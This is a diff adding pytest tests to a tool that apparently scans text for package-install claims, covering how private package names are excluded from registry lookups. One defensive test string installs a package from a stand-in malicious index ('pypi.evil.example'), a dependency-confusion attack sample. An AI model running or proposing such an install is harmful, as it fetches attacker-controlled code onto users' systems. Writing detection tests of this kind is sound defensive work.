@@ -122,3 +122,45 @@ def test_big_npm_package_age_is_not_checked_and_says_so():
     f = dated("2026-12-26T00:00:00.000Z", "2026-12-26T00:00:00.000Z", npm=True, n=300)
     r = check_claims(extract_claims("npm install foo@2.0.0"), fetch=f, now=NOW)[0]
     assert r["package_age_days"] is None and "age not checked" in describe(r)
+
+
+def test_private_exact_name_is_not_looked_up_and_is_reported():
+    from readguard.sources import check_claims, parse_private
+    seen, silenced = [], []
+    def fetch(u, t):
+        seen.append(u)
+        return 404, None
+    r = check_claims(extract_claims("upgrade acme-utils to 1.2.3; upgrade acme-utils-evil to 1.2.3"), fetch=fetch,
+                     private=parse_private("acme-utils"), silenced=silenced)
+    assert [x["verdict"] for x in r] == ["private", "package-not-found"]  # a longer name is not covered
+    assert silenced == [{"entry": "acme-utils", "package": "acme-utils", "version": "1.2.3"}]
+    assert seen and all("acme-utils-evil" in u for u in seen)  # the private name never left the machine
+
+
+def test_private_prefix_is_opt_in_and_not_too_broad():
+    import pytest
+    from readguard.sources import parse_private, private_entry
+    c = {"ecosystem": "npm", "package": "@Acme/logger", "version": "1.0.0"}
+    assert private_entry(c, parse_private("@acme/*")) == "@acme/*" and private_entry(c, parse_private("@acme/")) is None
+    for bad in ("*", "ab*", "@a/*", "ac*me"):
+        with pytest.raises(ValueError):
+            parse_private(bad)
+
+
+def test_private_spelling_is_loose_only_for_pip():
+    from readguard.sources import private_entry
+    c = {"package": "Acme_Utils", "version": "1.0"}
+    assert private_entry({**c, "ecosystem": "pypi"}, ["acme-utils"]) and not private_entry({**c, "ecosystem": "npm"}, ["acme-utils"])
+    assert not private_entry({**c, "ecosystem": "any"}, ["acme-utils"])
+
+
+def test_private_report_lists_unused_entries():
+    from readguard.scan import private_report
+    s = {"entry": "a-lib", "package": "a-lib", "version": "1.0"}
+    assert private_report(["a-lib", "old-lib"], [s, s]) == {"silenced": [s], "unused": ["old-lib"]}
+
+
+def test_private_entry_does_not_silence_the_text_rules():
+    from readguard.rules import check
+    t = "pip install acme-utils==1.0 --index-url https://pypi.evil.example/simple"
+    assert check(t) and source_findings(t, fetch=fake_fetch, private=["acme-utils"]) == []
